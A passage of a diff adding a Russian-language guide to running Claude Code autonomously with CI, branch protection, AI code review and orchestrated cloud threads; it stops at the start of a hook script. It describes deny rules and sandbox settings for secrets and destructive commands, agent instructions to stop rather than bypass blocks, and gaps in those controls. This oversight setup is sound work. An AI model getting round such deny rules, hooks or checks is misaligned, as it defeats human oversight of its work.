+          <p class="sub-label">Что изменить</p>
+          <ol>
+            <li>Нужно, чтобы CI запускал <code>scripts/check.sh</code> на каждый PR, и нужен файл <code>CODEOWNERS</code>. Claude может написать оба файла за вас:</li>
+          </ol>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Промпт</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>Добавь GitHub Actions workflow, который запускает scripts/check.sh на каждый PR, плюс проверки, которые мы вынесли сюда как слишком медленные. Не ставь эту джобу под условие (if) и не передавай ей никаких секретов деплоя.
+
+Затем напиши .github/CODEOWNERS со всеми файлами, от которых зависит прохождение проверок, с владельцем [команда]. Покажи мне оба файла и скажи точное имя джобы, которое мне нужно сделать обязательным.</pre>
+          </div>
+
+          <ol start="2">
+            <li>Когда это будет влито, защитите основную ветку: требуйте PR, вашу CI-джобу и одобрение от code owners. Claude пушит от вашего имени, поэтому убедитесь, что правила действуют и для администраторов. Если вы работаете в одиночку, вы не сможете аппрувить собственный PR — тогда требование ревью можно пропустить, при условии что мерж сам по себе не запускает деплой.</li>
+            <li>Чтобы убедиться, что защита работает, откройте PR с падающим тестом и проверьте, действительно ли его нельзя влить.</li>
+            <li>Auto-fix можно включать для каждого PR отдельно — через меню <code>⋯</code> в карточке <strong>Changes</strong> или командой <code>/autofix-pr</code> на этой ветке (если только комментарий в вашем репозитории не способен запустить деплой).</li>
+          </ol>
+
+          <p class="sub-label">Полезно знать</p>
+          <ul>
+            <li>Раз уж вы зашли в настройки веток, заодно включите требование актуальной ветки (up-to-date branch), сброс аппрувов при новых коммитах и уберите себя из списка обхода (bypass list). То же самое сделайте для всех остальных веток, с которых идёт деплой.</li>
+            <li>Любой, у кого есть доступ на запись, может выставить статус проверки — поэтому обязательно требуйте джобу по имени и привяжите её именно к GitHub Actions. Пропущенная (skipped) джоба тоже считается пройденной, поэтому нельзя ставить её под условие.</li>
+            <li>Auto-fix отвечает на комментарии с вашего аккаунта GitHub, хотя и указывает, что их написал Claude Code.</li>
+            <li>Если репозиторий приватный, для правил веток, code owners и environments понадобится платный тариф GitHub.</li>
+          </ul>
+        </section>
+
+        <!-- SECTION 9: CODE REVIEW -->
+        <section class="art-section" id="let-claude-review-every-pr-first" data-toc="9. Пусть Claude ревьюит PR первым">
+          <h2>Пусть Claude ревьюит каждый PR первым</h2>
+
+          <p>
+            Но CI ловит только то, для чего вы написали проверку. Всё остальное мы раньше проверяли сами — но никто не способен прочитать каждую строчку, выходящую из десятков сессий.
+          </p>
+          <p>
+            <a href="https://claude.dev/blog/solving-code-review-at-anthropic/" target="_blank" rel="noopener">В нашей команде</a> каждый PR сначала ревьюит Claude. Это другая сессия, не та, что писала код, поэтому она приходит со свежим контекстом, а отдельная группа агентов перепроверяет каждый найденный ею баг.
+          </p>
+
+          <div class="art-schema">
+            <div class="sh"><span><strong>Схема 11</strong> · Многоуровневое ревью</span><span>свежий контекст + риск</span></div>
+            <div class="sb">
+              <div class="schema-row"><span class="schema-tag ok">3 PR → CI ✓</span><span>Все три PR прошли автоматические проверки CI</span></div>
+              <div class="schema-row"><span class="schema-tag bad">РЕВЬЮ CLAUDE</span><span>Свежий Claude проверяет каждый PR и находит баг в миграции auth → PR возвращается и чинится</span></div>
+              <div class="schema-divider"></div>
+              <div class="schema-row"><span class="schema-tag ok">ДОКУМЕНТАЦИЯ</span><span>Мержится без участия человека</span></div>
+              <div class="schema-row"><span class="schema-tag ask">НЕСТАБИЛЬНЫЙ ТЕСТ</span><span>Нужен 1 ревьюер</span></div>
+              <div class="schema-row"><span class="schema-tag bad">МИГРАЦИЯ AUTH</span><span>Нужны 2 ревьюера</span></div>
+            </div>
+            <div class="sc">Сначала каждый PR проходит свежего агента-ревьюера, а число живых ревьюеров определяется уровнем риска изменений.</div>
+          </div>
+
+          <p>Для вашего репозитория (для доверенных авторов) схема может выглядеть так:</p>
+
+          <div class="art-table">
+            <table>
+              <thead>
+                <tr>
+                  <th>Этап</th>
+                  <th>Что происходит</th>
+                  <th>Как настроить</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>До PR</td>
+                  <td>Claude прогоняет проверки и приложение, а дифф получает свежее ревью</td>
+                  <td><code>scripts/check.sh</code>, <code>verify</code> и <code>/code-review</code></td>
+                </tr>
+                <tr>
+                  <td>В PR</td>
+                  <td>Claude ищет баги и комментирует конкретные строки</td>
+                  <td><a href="https://code.claude.com/docs/en/code-review" target="_blank" rel="noopener">Code Review</a> или <a href="https://code.claude.com/docs/en/github-actions" target="_blank" rel="noopener">GitHub Action</a></td>
+                </tr>
+                <tr>
+                  <td>Безопасность</td>
+                  <td>Отдельное ревью исключительно по безопасности</td>
+                  <td><code>/security-review</code> или Action (для доверенных PR)</td>
+                </tr>
+                <tr>
+                  <td>Замечания</td>
+                  <td>Исправляются или закрываются с объяснением причины</td>
+                  <td>Auto-fix или <code>/ship</code> плюс правило ветки</td>
+                </tr>
+                <tr>
+                  <td>Одобрение</td>
+                  <td>Никто, один человек или двое</td>
+                  <td>Правила веток и code owners</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <div class="note-box">
+            <p><strong>Попробуйте:</strong> вы можете запустить <code>/code-review</code> прямо на той ветке, с которой работаете сейчас, на любом тарифе. В документации также <a href="https://code.claude.com/docs/en/code-review#compare-ways-to-get-a-review" target="_blank" rel="noopener">сравниваются разные способы ревью</a>.</p>
+          </div>
+
+          <h3 id="tell-the-reviewer-what-matters">Расскажите ревьюеру, что важно</h3>
+          <p>
+            Этот ревьюер ещё не знает, что именно критично в вашем коде, поэтому вы можете рассказать ему об этом в файле <a href="https://code.claude.com/docs/en/code-review-customize" target="_blank" rel="noopener"><code>REVIEW.md</code></a>. Написать его должен владелец кода, и он совсем не обязан быть длинным:
+          </p>
+
+          <div class="art-code">
+            <div class="ch"><span>Код<span class="lang">Markdown</span></span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre><span class="kw"># Review instructions</span>
+
+Провал в этом репозитории означает [худшее, к чему здесь может привести баг,
+например «кто-то видит данные другого пользователя»]. Это всегда Important.
+
+- Любое утверждение о поведении должно ссылаться на файл и строку как доказательство.
+- Если баг является частью паттерна, укажи это, чтобы исправили все случаи.
+- Когда меняется [эта часть], проверяй [что сломалось там в прошлый раз].
+- Пропускай lock-файлы, сгенерированный код и всё, что уже проверяет CI.
+- Стиль и нейминг — это Nit. Сообщай максимум о пяти таких замечаниях.</pre>
+          </div>
+
+          <p>
+            Обязательно оставьте последнюю строчку. Вы-то можете просто проигнорировать придирку (nit), но Claude пойдёт её чинить — появится новый коммит, затем новое ревью, и так по кругу. Один из наших PR <a href="https://claude.dev/blog/solving-code-review-at-anthropic/" target="_blank" rel="noopener">прошёл больше пятидесяти раундов</a> ревью и правок за одну ночь.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Имейте в виду:</strong> при повторном ревью PR Code Review теперь фокусируется только на том, что изменилось. Если вы настраиваете собственного ревьюера, сделайте так же и ограничьте число раундов.</p>
+          </div>
+
+          <h3 id="decide-what-you-review">Решите, что ревьюите вы сами</h3>
+          <p>
+            То, сколько мы всё ещё проверяем лично, <a href="https://claude.dev/blog/our-prs-doubled-every-45-days/" target="_blank" rel="noopener">зависит от риска</a>. В нашей команде для доверенных авторов это устроено так:
+          </p>
+
+          <div class="art-table">
+            <table>
+              <thead>
+                <tr>
+                  <th>Изменение</th>
+                  <th>Сколько людей ревьюят</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>Мелкие изменения — документация или тексты</td>
+                  <td>Никто, как только автоматическое ревью и проверки безопасности зелёные</td>
+                </tr>
+                <tr>
+                  <td>Обычные продуктовые изменения</td>
+                  <td>Один, и это может быть тот, кто ставил задачу</td>
+                </tr>
+                <tr>
+                  <td>Самые рискованные изменения</td>
+                  <td>Двое</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <p>
+            Выбирать категорию не должен сам автор, иначе рискованная правка может проскочить мимо ревью. Поэтому внесите рискованные пути в <code>CODEOWNERS</code> тоже.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Попробуйте:</strong> пройдитесь по своим последним десяти влитым PR и прикиньте, к какой из трёх категорий попал бы каждый. Файлы из самых рискованных — отличная отправная точка для списка.
+            </p>
+          </div>
+
+          <p>
+            Полезно думать о PR как о трёх отдельных задачах. Claude может помочь со всеми тремя, но в идеале вы не хотите, чтобы агент, написавший код, сам же ревьюил или одобрял свою работу. Разделите это так:
+          </p>
+          <ol>
+            <li><strong>Свежий агент находит проблемы</strong>, потому что не он писал этот код.</li>
+            <li><strong>Агент, работающий над PR, их чинит</strong>, потому что у него есть контекст.</li>
+            <li><strong>Ваши правила решают, можно ли влить PR</strong>, потому что вы написали их ещё до появления этого PR.</li>
+          </ol>
+
+          <h3 id="handle-what-comes-back-after-the-pr-opens">Обрабатывайте всё, что прилетает после открытия PR</h3>
+          <p>
+            Даже когда всё это настроено, остаётся этап после открытия PR. Падает проверка или прилетает ревью — и кому-то нужно вернуться к ветке. Если вы работаете на своей машине, можно просто выполнить <code>/ship</code>, когда изменение готово.
+          </p>
+          <p>
+            Тогда Claude сам откроет PR, проверит его через <code>/code-review</code> и отработает всё, что придёт в ответ: упавшую проверку, конфликт мержа или комментарий от команды. Правда, делает он это в вашей локальной сессии, так что ноутбук не должен засыпать, а вам нужно оставаться на этой ветке. А что именно можно влить, по-прежнему решают правила веток — эта часть не меняется.
+          </p>
+          <p>
+            Если вы хотите то же самое для всей команды, администратор может включить <a href="https://code.claude.com/docs/en/claude-ship" target="_blank" rel="noopener">Claude Ship</a> на GitHub-репозитории — он закрывает ровно те же три задачи. Code Review находит проблемы, PR Steward (бета) работает над ними (он спроектирован так, чтобы не аппрувить и не мержить), а Claude Approvals (бета) может одобрять PR на основе файла политик в вашем репозитории.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Имейте в виду:</strong> это доступно на Team и Enterprise, а PR Steward и Approvals находятся в бете. Ship тарифицируется по токенам, поэтому сначала задайте лимит расходов. Запустите Approvals в режиме наблюдения (observe mode), чтобы увидеть, что он сделал бы, прежде чем разрешать ему аппрувить что-либо, и добавьте файл политик в <code>CODEOWNERS</code>. Убедитесь, что правило в политике упоминает Code Review — иначе автоматические ревью остановятся. Если политика использует ревью Claude, оно всё равно тарифицируется даже в режиме наблюдения.</p>
+          </div>
+
+          <p class="sub-label">Что изменить</p>
+          <ol>
+            <li>Начните с ревьюера всего на одном репозитории. Проще всего сделать это через GitHub Action: выполните <code>/install-github-app</code> и выберите review workflow. Это сохранит ваш токен как секрет репозитория, так что он будет защищён ровно так же, как остальные секреты CI. Если вы на Team или Enterprise, Owner может вместо этого включить Code Review — он списывается с usage credits, поэтому стоит выставить лимит расходов.</li>
+            <li>Затем влейте ваш <code>REVIEW.md</code> и добавьте его в <code>CODEOWNERS</code>. Само по себе ревью от Claude не блокирует мерж, поэтому также включите требование закрывать все обсуждения (resolved conversations).</li>
+            <li>Для крупного изменения можно получить ревью ещё до открытия PR. Это сильнее расходует лимит тарифа, так что для мелочей оно того не стоит. Добавьте это в ваш <code>prompt.txt</code>:</li>
+          </ol>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Промпт</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>Перед открытием PR отдай одному субагенту постановку задачи и дифф и попроси его сообщить обо всём, что он найдёт, опираясь на REVIEW.md из нашей основной ветки. Затем попроси ещё одного субагента перепроверить эти находки по коду.
+
+Исправь те, которые подтвердились, а остальные перечисли в описании PR с объяснением причины. Одного раунда достаточно.</pre>
+          </div>
+
+          <ol start="4">
+            <li>Какие-то баги всё равно будут проскакивать, поэтому раз в несколько недель можно просить Claude превращать их в правила. Этот промпт нужно запускать на своей машине, потому что <code>gh pr</code> не работает в облаке:</li>
+          </ol>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Промпт</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>Я хочу, чтобы одни и те же баги не проскакивали дважды. С помощью gh пройдись по комментариям на ревью и откатам (reverts) наших последних 50 влитых PR и найди проблемы, которые встретились хотя бы в двух из них.
+
+Для каждой, которую ещё не закрывают CI или REVIEW.md, предложи тест или правило линтера — либо одну строчку для REVIEW.md, если инструментами это не поймать. Приложи ссылки на PR и пока просто дай мне список.</pre>
+          </div>
+
+          <p class="sub-label">Полезно знать</p>
+          <ul>
+            <li>Из этих ревьюеров Code Review и <code>/code-review</code> сами читают <code>REVIEW.md</code> (влитую версию, чтобы PR не мог поменять правила под себя). GitHub Action этого не делает. В Code Review строчки, ослабляющие строгость (например, лимит придирок), действуют только при защищённой основной ветке (ruleset засчитывается, только если он ограничивает обновления либо требует аппрув, который сбрасывается новыми коммитами или получен после последнего пуша).</li>
+            <li>Claude также может закрывать обсуждения (resolve conversations) от вашего имени, поэтому стоит просматривать те, что были закрыты без исправления.</li>
+            <li>Если у вас нет <code>/ship</code>, сначала обновите Claude Code. Он расходует обычный лимит Claude Code и не включает Approvals. Если PR уже открыт, команда <code>/steward</code> берёт на себя только часть с наблюдением. Кроме того, <code>/ship</code> коммитит ваши незакоммиченные правки (не в публичном репозитории) и запускает тесты от вашего имени — поэтому сначала проверьте <code>git status</code> и используйте его только там, где вы доверяете каждому, кто может мержить.</li>
+          </ul>
+        </section>
+
+        <!-- SECTION 10: ORCHESTRATING -->
+        <section class="art-section" id="let-one-session-start-the-others" data-toc="10. Одна сессия запускает другие">
+          <span class="part-kicker">Часть 4 из 4 · Оркестрация</span>
+          <h2>Пусть одна сессия запускает остальные</h2>
+
+          <p>
+            Осталась ещё одна вещь, которую вы всё ещё делаете сами — запускаете все эти сессии. Это уже отличная точка: вы полностью контролируете, что стартует и когда считать задачу выполненной.
+          </p>
+          <p>
+            Но ещё одно изменение в том, что вам больше не обязательно запускать все эти сессии вручную. Вместо этого у вас есть одна главная сессия, которая, по сути, является оркестратором. Вы говорите ей, что нужно сделать, она разбивает это на части, запускает отдельную сессию под каждую задачу и отслеживает то, что возвращается обратно. Так что вместо общения с восемью сессиями вы общаетесь с одной.
+          </p>
+
+          <div class="art-schema">
+            <div class="sh"><span><strong>Схема 12</strong> · Координатор и потоки</span><span>оркестрация</span></div>
+            <div class="sb">
+              <div class="schema-row"><span class="schema-tag ask">ВЫ → ГЛАВНАЯ</span><span>Ставите главной сессии 4 задачи</span></div>
+              <div class="schema-row"><span class="schema-tag">4 ПОТОКА</span><span>Координатор запускает по облачному потоку на каждую задачу</span></div>
+              <div class="schema-row"><span class="schema-tag bad">ВОЗВРАТ</span><span>Отправляет миграцию auth обратно, потому что она не доделана</span></div>
+              <div class="schema-row"><span class="schema-tag ok">CI → ВЫ</span><span>Все PR проходят одинаковый CI, а вы ревьюите итоговый результат</span></div>
+            </div>
+            <div class="sc">Главная сессия держит в голове общую картину, раздаёт задачи потокам и возвращает недоделки, не загружая вас каждым шагом.</div>
+          </div>
+
+          <p>
+            Это уже видно в таком инструменте, как <a href="https://code.claude.com/docs/en/claude-projects" target="_blank" rel="noopener">Claude Code Projects</a>. Там главная сессия называется <strong>координатором (coordinator)</strong>, и она запускает <strong>поток (thread)</strong> для каждой задачи. По умолчанию поток работает в облаке на собственной машине, отчитывается, когда готов, и продолжает следить за своим PR. Главная сессия видит именно эти отчёты, а не каждый отдельный шаг.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Имейте в виду:</strong> Projects сейчас в бете и ещё раскатываются. Если доступа пока нет, можно <a href="https://claude.com/form/projects" target="_blank" rel="noopener">встать в лист ожидания</a> (на Team и Enterprise попросите Owner включить их) или просто запускать <code>claude --cloud</code> по разу на каждую задачу. Ваши deny-правила и хук там даже будут работать — просто главной сессией пока остаётесь вы сами.</p>
+          </div>
+
+          <p>
+            С такой настройкой вы также перестаёте писать длинный промпт под каждую сессию. Вы один раз описываете, как здесь делается работа, а дальше просто говорите, что нужно сделать и чего Claude не может знать из кода. Например:
+          </p>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Промпт</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>Переведи веб-приложение с API v1, его отключают в следующем месяце. Готово, когда ничего внутри больше не вызывает v1 и есть тест, показывающий, что пользователи остаются залогинены. Мобильные роуты пока не трогай, и запомни это для следующих потоков.</pre>
+          </div>
+
+          <p>
+            Вот и весь промпт. Claude сам решает, как разбить работу, запускает потоки и следит за ними. Дальше это один непрерывный разговор, куда вы просто подкидываете задачи по мере их появления.
+          </p>
+          <p>
+            Ещё один плюс: в такой схеме нам не приходится управлять контекстом, потому что это происходит автоматически. Нам больше не нужно думать, когда делать compact или clear. При этом выходящие отсюда PR всё равно проходят через ровно тот же CI, так что эта часть не меняется.
+          </p>
+
+          <h3 id="check-what-a-thread-gets-from-your-repo">Проверьте, что поток получает из вашего репозитория</h3>
+          <p>
+            Однако не всё из того, что мы только что настроили, переносится автоматически. Облачные потоки не читают <code>.claude/settings.json</code> из вашего репозитория, поэтому именно здесь всё должны ловить ваши CI и ревью:
+          </p>
+
+          <div class="art-table">
+            <table>
+              <thead>
+                <tr>
+                  <th></th>
+                  <th>Ваша машина</th>
+                  <th>Облачная сессия (1 репо)</th>
+                  <th>Поток Project в облаке</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><code>CLAUDE.md</code> в корне</td>
+                  <td>Да</td>
+                  <td>Да</td>
+                  <td>Да</td>
+                </tr>
+                <tr>
+                  <td>Auto mode</td>
+                  <td>По умолчанию</td>
+                  <td>Обычно, но проверьте выпадающий список</td>
+                  <td>По умолчанию</td>
+                </tr>
+                <tr>
+                  <td>Deny-правила и хуки из репозитория</td>
+                  <td>Да</td>
+                  <td>Да</td>
+                  <td>Нет</td>
+                </tr>
+                <tr>
+                  <td>Навыки (skills) в репозитории</td>
+                  <td>Да</td>
+                  <td>Да</td>
+                  <td>Обычно</td>
+                </tr>
+                <tr>
+                  <td>CI на PR</td>
+                  <td>Да</td>
+                  <td>Да</td>
+                  <td>Да</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <p>
+            Зато каждый поток получает инструкции вашего проекта (project instructions), так что это отличное место, чтобы записать, что вы сами проверили бы перед тем, как назвать работу готовой. Только помните: это всё ещё промпт, а не жёсткое ограничение.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Подробнее:</strong> в документации есть полный список того, <a href="https://code.claude.com/docs/en/claude-projects#what-threads-pick-up-from-your-repositories" target="_blank" rel="noopener">что потоки подхватывают из ваших репозиториев</a>. А если вы хотите, чтобы Claude вёл проект по-другому, вы можете <a href="https://code.claude.com/docs/en/claude-projects#tune-how-claude-runs-a-project" target="_blank" rel="noopener">просто сказать ему об этом</a>.</p>
+          </div>
+
+          <h3 id="start-a-session-from-a-schedule-or-an-event">Запускайте сессию по расписанию или по событию</h3>
+          <p>
+            Иногда вам даже не нужно отправлять первое сообщение. Если работа приходит по расписанию или по событию — например, новый PR или API-вызов от упавшей ночной сборки — сессию может запустить <a href="https://code.claude.com/docs/en/routines" target="_blank" rel="noopener">запланированная задача (scheduled task)</a>. А если задача всё равно рождается в треде Slack, для этого есть <a href="https://claude.com/product/tag" target="_blank" rel="noopener">Claude Tag</a>.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Попробуйте:</strong> если выполнить <code>/schedule</code> в терминале, Claude пошагово проведёт вас через настройку. Правда, scheduled tasks пока в статусе research preview, а Claude Tag доступен на тарифах Team и Enterprise.</p>
+          </div>
+
+          <p class="sub-label">Что изменить</p>
+          <ol>
+            <li>Потоки стартуют от вашей основной ветки, поэтому сначала убедитесь, что <code>scripts/check.sh</code> и навык <code>verify</code> уже влиты. Затем, если у вас есть доступ к Projects, создайте проект и добавьте репозиторий.</li>
+            <li>Облачное окружение выбирается в <strong>Project settings</strong>. Ваши deny-правила здесь не действуют, поэтому выдавайте только те секреты и хосты, которыми можно пользоваться каждому потоку. Auto-fix здесь тоже уже включён, так что пропустите репозитории, где комментарий может запустить деплой.</li>
+            <li>Затем добавьте инструкции проекта в разделе <strong>General</strong>:</li>
+          </ol>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Промпт</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>Этот проект отвечает за [область и в каком репозитории].
+
+Задача готова, когда проходит scripts/check.sh и выполнены шаги из .claude/skills/verify/SKILL.md. Прикладывай вывод в отчёте.
+
+[Эти тесты и файлы] трогать нельзя, потому что они определяют, пройдены ли проверки. Если что-то из них выглядит ошибочным или ты не можешь дотянуться до нужного ресурса, остановись и скажи, что тебя блокирует, вместо того чтобы обходить проблему.
+
+Спрашивай меня перед [любым действием, выходящим за пределы репозитория, например деплоем или отправкой сообщения]. Когда закончишь, открой PR.</pre>
+          </div>
+
+          <ol start="4">
+            <li>Теперь можно отправлять первые задачи. Каждый поток — это полноценная сессия, так что учитывайте это с точки зрения <a href="https://code.claude.com/docs/en/claude-projects#usage-and-cost" target="_blank" rel="noopener">расхода лимитов</a>. Вы также можете попросить Claude сначала предложить список потоков, прежде чем запускать их, чтобы сохранить контроль:</li>
+          </ol>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Промпт</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre>Вот что нужно сделать:
+1. [Задача и зачем]. Готово, когда [проверка].
+2. [Задача и зачем]. Готово, когда [проверка]. Она зависит от первой, так что дождись, пока первую вольют.
+
+Предложи потоки и дождись моего одобрения. Запускай не больше трёх одновременно и не запускай два потока, которые трогают одни и те же файлы. Если какой-то поток отчитался без вывода проверки, отправляй его обратно.</pre>
+          </div>
+
+          <p class="sub-label">Полезно знать</p>
+          <ul>
+            <li>Модели можно задавать отдельно: одну для главной сессии и другую для потоков. По умолчанию потоки работают на Opus, поэтому могут довольно быстро съедать лимит вашего тарифа.</li>
+            <li>Облачные потоки могут пользоваться всеми коннекторами, подключёнными к вашему аккаунту, так что имейте это в виду, подключая что-то новое.</li>
+            <li>Если поток запрашивает разрешение, он ждёт, пока вы не ответите. Сделать это всегда можно прямо внутри самого потока.</li>
+            <li>Вы также можете <a href="https://code.claude.com/docs/en/claude-projects#run-a-thread-on-your-own-computer" target="_blank" rel="noopener">запустить поток на собственном компьютере</a>, если хотите, чтобы применялись ваши правила и хуки.</li>
+            <li>Отдельной настройки для ограничения числа потоков нет, поэтому лимит «не больше трёх» — это просто просьба.</li>
+          </ul>
+        </section>
+
+        <!-- SECTION 11: CONCLUSION + MASTER PROMPT -->
+        <section class="art-section" id="give-claude-a-bigger-task" data-toc="11. Дайте задачу покрупнее">
+          <h2>Дайте Claude задачу покрупнее</h2>
+
+          <p>
+            Если оглянуться на те старые лучшие практики, все они никуда не делись — они просто переехали:
+          </p>
+
+          <div class="art-table">
+            <table>
+              <thead>
+                <tr>
+                  <th>Что раньше делали мы</th>
+                  <th>Что делает это теперь</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>Направляли</td>
+                  <td>Модель</td>
+                </tr>
+                <tr>
+                  <td>Одобряли</td>
+                  <td>Auto mode</td>
+                </tr>
+                <tr>
+                  <td>Говорили «нет»</td>
+                  <td>Ваши deny-правила и окружение</td>
+                </tr>
+                <tr>
+                  <td>Проверяли</td>
+                  <td>Ваши тесты, хуки, CI и свежий ревьюер</td>
+                </tr>
+                <tr>
+                  <td>Запускали сессии</td>
+                  <td>Вы или главная сессия</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <p>
+            То есть почти всё, что раньше мы делали руками, теперь делает либо модель, либо обвязка, либо окружение. Мы всё ещё остаёмся там, чтобы запустить самую первую сессию и проревьюить то, что получилось на выходе.
+          </p>
+          <p>
+            Поскольку модели стали намного лучше работать автономно часами, давайте Claude крупные задачи и позволяйте ему бежать. Убедитесь, что ваши проверки и CI настроены так, чтобы ничего нельзя было влить, пока они не зелёные, а окружение — так, чтобы Claude мог дотянуться только до того, что нужно для задачи. А затем смотрите, где сессии всё ещё застревают или требуют вас: именно это и станет следующей вещью, которую стоит передать ему.
+          </p>
+
+          <div class="note-box">
+            <p><strong>Попробуйте:</strong> чтобы было проще начать, вы можете вставить этот промпт в Claude Code на своей машине из корня репозитория. Он проверит, что у вас уже есть, поможет настроить недостающее и задаст по ходу несколько вопросов — так что на этом шаге оставайтесь рядом.</p>
+          </div>
+
+          <div class="art-code art-prompt">
+            <div class="ch"><span>Мастер-промпт настройки</span><button class="copy-btn" type="button">Копировать</button></div>
+            <pre># Настрой этот репозиторий для длительных сессий
+
+Я хочу отдавать тебе крупную задачу в облачной сессии, оставлять её работать и доверять PR, который вернётся на выходе. Мы закончили, когда пробелы, которые я соглашусь закрыть, закоммичены в новую ветку, ты показал мне, что проверки работают, и у меня есть список того, что осталось сделать мне самому.
+
+## Как выглядит хорошая настройка
+
+Переведи это на мой стек. Claude Code быстро меняется, поэтому сверяй каждую настройку с моей версией и документацией Claude Code. Если они расходятся с этим списком, следуй документации и скажи мне.
+
+1. Инструкции. В CLAUDE.md лежит только то, чего не видно из кода, плюс команда запуска тестов. Никаких экскурсий по папкам, никакого капса, и каждое правило объясняет «почему». Правило, которое нельзя нарушать, становится deny-правилом, хуком или проверкой в CI.
+
+2. Auto mode. Старые allow-правила обходят классификатор, поэтому те, что мне не нужны, стоит убрать. Репозитории и хосты, которым я доверяю, идут в autoMode.environment в ~/.claude/settings.json, с сохранением "$defaults". Из репозитория это не читается и в облако не переносится.
+
+3. Deny-правила в .claude/settings.json для того, что нельзя отменить: Read-правило для каждого игнорируемого файла с секретом и Bash-правила для команд, которые сбрасывают незакоммиченную работу, мержат, публикуют, деплоят или удаляют данные. Ключи в моей домашней папке получают Read-правило в моих личных настройках. Bash-правила проверяют только текст команды.
+
+4. Песочница (Sandbox) в моих личных настройках: sandbox.enabled и failIfUnavailable в true, allowUnsandboxedCommands и autoAllowBashIfSandboxed в false, и запись deny в sandbox.credentials.envVars для каждого токена в моём shell. Сначала тестам нужен собственный env-файл с фиктивными значениями. Тест-раннер никогда не попадает в excludedCommands. Пропусти этот пункт на нативной Windows.
+
+5. Облачное окружение. Ограниченный доступ к сети только с нужными нам доменами, setup-скрипт короче пяти минут, тестовые значения в переменных окружения и реальные ключи только как сетевые секреты с минимальными правами.
+
+6. Проверки. Приёмочные тесты для первой задачи, которые я ревьюю до любых правок кода; навык в .claude/skills/verify/SKILL.md для реального запуска проекта; и scripts/check.sh, который работает на Ubuntu из свежего клона, сам поднимает нужные сервисы, остаётся быстрым и завершается с ошибкой, если что-то упало.
+
+7. Stop-хук. Command-хук на Stop в .claude/settings.json с "command": "bash" и "args": ["${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh"], и скрипт из конца этого промпта, скопированный как есть. Edit deny-правила защищают папку хуков, файлы настроек, check.sh и приёмочные тесты.
+
+8. CI. Запускает check.sh на каждый PR плюс то, что слишком медленно для хука. CODEOWNERS перечисляет все файлы, определяющие прохождение проверок, и рискованные пути. Основная ветка требует PR, CI-джобу по имени, ревью от code owner (если я не работаю один), закрытые обсуждения и актуальную ветку — в том числе для админов. Ключи деплоя лежат в GitHub Environment, доступном только основной ветке.
+
+9. Ревью. Claude-ревьюер на PR и короткий REVIEW.md, в котором сказано, что здесь считается провалом, требуется файл и строка как доказательство, пропускается то, что уже проверяет CI, и придирки ограничены пятью. На Team или Enterprise ревьюером может быть Claude Ship — с Approvals сначала в observe mode, его файлом политик в CODEOWNERS и правилом, явно упоминающим Code Review.
+
+10. Projects. Облачные потоки не загружают deny-правила и хуки репозитория, поэтому инструкции проекта описывают, что значит «готово» и что трогать нельзя, а остальное должен ловить CI.
+
+## Как работать
+
+Сначала посмотри. Проверь мою версию Claude Code, файлы CLAUDE.md, правила, навыки, хуки, .claude/settings.json, как запускаются тесты и CI, CODEOWNERS и правила основной ветки (используй gh, только чтение). В некоторых файлах могут быть секреты, и я не хочу, чтобы они попали в этот транскрипт. Поэтому не открывай ~/.claude.json и мои .env-файлы, а для ~/.claude/settings.json и .claude/settings.local.json используй jq, чтобы вывести ключи и посчитать правила. Дай мне одну короткую таблицу: что у меня уже есть, чего не хватает и что неприменимо по каждому из десяти пунктов — и скажи, какие три пробела самые рискованные и почему.
+
+Спроси то, чего не смог найти, по одному вопросу за раз и со своим лучшим предположением: на каком я тарифе, что здесь нельзя отменить, какие пути рискованные, кто ревьюит, может ли мерж или комментарий запустить деплой, и какую задачу я хочу передать первой и что для неё означает «готово». Затем предложи, что чинить, а что пропустить. Небольшая настройка, которую я понимаю, лучше полной.
+
+Чини в новой ветке, начиная с самого рискованного, сначала убедившись, что у меня нет незакоммиченных изменений. Для каждого изменения скажи в двух предложениях, от чего оно меня защищает, покажи дифф и закоммить после моего «да». Deny-правила добавляй последними, одной правкой, потому что они вступают в силу сразу и заблокируют твои же правки. Пуш, настройки GitHub и мои личные файлы настроек оставь мне — вместо этого дай сниппет или шаги. Если что-то заблокировалось, скажи мне, что сделать, а не обходи блокировку.
+
+Покажи мне, что всё работает, в свежем клоне во временной папке, чтобы там не было моих игнорируемых файлов. Запусти on-stop.sh сам с CLAUDE_CODE_REMOTE=true и CLAUDE_PROJECT_DIR, указывающим на этот клон: один раз как есть и один раз с тестом, который ты нарочно сломал. Покажи мне вывод и коды возврата — они должны быть 0, а затем 2 — и удали потом /tmp/check.tries. Используй только фиктивные секреты и ничего, что реально публикует, пушит или деплоит. Если я не на Ubuntu, дай мне промпт, чтобы проверить это в облачной сессии.
+
+Закончи тем, что мне нужно сделать дальше: команды, которые мне нужно запустить самому (например, /doctor prompt-audit, /permissions, /auto-mode-setup и /install-github-app), что выставить в GitHub и на claude.ai, значения для облачного окружения, prompt.txt для моей первой задачи и инструкции проекта, если у меня есть Projects. И скажи, что ты не смог проверить.
+
+## Скрипт хука
+
+```bash
